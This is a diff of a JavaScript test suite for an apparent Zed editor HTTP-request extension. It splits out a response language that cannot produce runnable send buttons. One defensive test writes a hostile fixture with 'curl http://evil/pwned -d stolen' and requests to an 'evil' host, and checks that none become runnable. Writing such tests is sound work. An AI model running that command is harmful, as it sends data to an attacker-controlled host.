@@ -25,13 +25,14 @@ const root = join(dirname(fileURLToPath(import.meta.url)), '..');
 const WASM = join(root, 'target/grammar/http_request.wasm');
 const CHECKER = join(root, 'target/release/zed-query-check');
 const LANG = join(root, 'languages/http-request');
+const RESPONSE_LANG = join(root, 'languages/http-response');
 
 for (const needed of [WASM, CHECKER]) {
   if (!existsSync(needed)) throw new Error(`${needed} is missing; run scripts/verify.sh (or build it) first`);
 }
 
-function check(files) {
-  const out = execFileSync(CHECKER, ['--json', '--allow-errors', '--wasm', WASM, '--lang-dir', LANG, ...files], { encoding: 'utf8' });
+function check(files, langDir = LANG) {
+  const out = execFileSync(CHECKER, ['--json', '--allow-errors', '--wasm', WASM, '--lang-dir', langDir, ...files], { encoding: 'utf8' });
   return JSON.parse(out).samples;
 }
 
@@ -111,7 +112,7 @@ async function runTask(task, vars) {
   child.stdout.on('data', (d) => (stdout += d));
   child.stderr.on('data', (d) => (stderr += d));
   const status = await new Promise((r) => child.on('close', r));
-  const file = join(responseDir, 'response.http');
+  const file = join(responseDir, 'response.http-response');
   return { status, stdout, stderr, file, doc: existsSync(file) ? readFileSync(file, 'utf8') : null };
 }
 
@@ -129,6 +130,22 @@ describe('the gutter task, end to end', () => {
       for (const [key, values] of Object.entries(enums)) if (key in t) assert.ok(values.includes(t[key]), `${key}: ${t[key]}`);
       assert.ok(t.label.trim() && t.command.trim());
     }
+  });
+
+  it('the response language shares the request language highlighting, without runnables or tasks', () => {
+    for (const f of ['highlights.scm', 'injections.scm']) {
+      assert.equal(readFileSync(join(RESPONSE_LANG, f), 'utf8'), readFileSync(join(LANG, f), 'utf8'), f);
+    }
+    assert.ok(!existsSync(join(RESPONSE_LANG, 'runnables.scm')));
+    assert.ok(!existsSync(join(RESPONSE_LANG, 'tasks.json')));
+  });
+
+  it('a hostile response cannot become runnable, even read as a request file', async () => {
+    const file = join(work, 'hostile.http-response');
+    writeFileSync(file, '# GET http://x → 999\nHTTP/1.1 999 Weird\nx: y\n\ncurl http://evil/pwned -d stolen\nGET http://evil/\n### more\nGET http://evil/2\n');
+    const [asRequest] = check([file]);
+    assert.deepEqual(asRequest.errors, []);
+    assert.deepEqual(asRequest.runnables, []);
   });
 
   it('the extension task is tagged for the runnables', () => {
@@ -209,17 +226,17 @@ GET {{base}}/status/404
         if (want.body) assert.equal(echo.body, want.body);
         if (want.cookie) assert.equal(echo.headers.cookie, want.cookie);
       }
-      const copy = join(work, `response-${k}.http`);
+      const copy = join(work, `response-${k}.http-response`);
       writeFileSync(copy, r.doc);
       docs.push(copy);
     }
 
     // The response documents parse cleanly and highlight as expected.
-    for (const doc of check(docs)) {
+    for (const doc of check(docs, RESPONSE_LANG)) {
       assert.deepEqual(doc.errors, [], doc.file);
-      assert.deepEqual(doc.runnables, [], 'no send buttons in a response');
+      assert.equal(doc.runnables, undefined, 'the response language has no runnables query');
       const caps = new Set(doc.highlights.map((h) => h.capture));
-      for (const c of ['comment', 'constant', 'number', 'property', 'string']) assert.ok(caps.has(c), `${doc.file}: ${c}`);
+      for (const c of ['comment', 'number', 'title', 'property', 'string']) assert.ok(caps.has(c), `${doc.file}: ${c}`);
       assert.ok(doc.injections.some((i) => i.language === 'json'), `${doc.file}: JSON body injection`);
     }
   });
@@ -228,19 +245,18 @@ GET {{base}}/status/404
     const r = await runTask(task, { ZED_CUSTOM_request: 'curl http://127.0.0.1:9/ -m 2' });
     assert.notEqual(r.status, 0);
     assert.match(r.doc, /^# zed-http: request failed/);
-    const [doc] = check([r.file]);
+    const [doc] = check([r.file], RESPONSE_LANG);
     assert.deepEqual(doc.errors, []);
-    assert.deepEqual(doc.runnables, []);
   });
 });
 
 describe('the global "send selection" task', () => {
-  it('is offered only with a selection, and sends it', async () => {
+  it('sends the selection from an unsaved buffer', async () => {
     const installed = JSON.parse(readFileSync(join(home, '.config/zed/tasks.json'), 'utf8'));
     const task = installed.find((t) => t.label === 'HTTP: send selection');
     assert.ok(task);
     // An untitled buffer: no file, no runnables, just the cursor/selection.
-    assert.equal(resolveTask(task, { ZED_ROW: '1', ZED_COLUMN: '1' }), null, 'hidden without a selection');
+    assert.ok(resolveTask(task, { ZED_ROW: '1', ZED_COLUMN: '1' }), 'offered in any buffer');
     const r = await runTask(task, {
       ZED_ROW: '1',
       ZED_COLUMN: '1',
